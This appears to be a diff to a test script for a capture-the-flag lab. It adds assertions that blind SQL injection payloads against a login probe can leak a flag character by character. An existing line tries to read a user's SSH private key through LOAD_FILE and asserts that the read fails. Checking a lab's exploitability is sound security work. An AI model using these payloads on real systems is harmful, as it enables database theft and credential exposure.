@@ -109,6 +109,9 @@ def main():
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
     assert login_probe(denied_key) == "1", "MariaDB should not be able to read Michael's mode-0600 private key"
+    assert login_probe("' OR IF(1=1,1,0)=1 -- -") == "1", "Boolean IF oracle is not behaving as expected"
+    assert login_probe("' OR IF((SELECT COUNT(*) FROM challenge_flags)>0,1,0)=1 -- -") == "1", "SQLi cannot read the Challenge Flag table"
+    assert login_probe("' OR IF(ASCII(SUBSTRING((SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'),1,1))=84,1,0)=1 -- -") == "1", "SQLi cannot read the first character of the database Flag"
     database_flag = extract_blind(
         "SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'",
         DATABASE_FLAG,
